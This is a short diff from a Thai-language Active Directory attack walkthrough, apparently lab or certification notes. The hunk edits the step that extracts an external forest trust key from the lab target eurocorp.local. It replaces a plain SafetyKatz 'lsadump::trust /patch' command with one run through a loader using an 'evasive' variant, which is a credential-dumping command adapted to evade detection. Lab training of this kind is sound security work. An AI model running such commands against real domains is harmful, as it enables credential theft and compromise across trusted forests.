@@ -72,7 +72,7 @@ eurocorp.local                      ← เป้าหมาย
 **ขั้นที่ 1 — ดึง Trust Key ของ External Trust**
 
 ```powershell
-SafetyKatz.exe -Command '"lsadump::trust /patch"'
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args '"lsadump::evasive-trust /patch"'
 ```
 
 หรือ
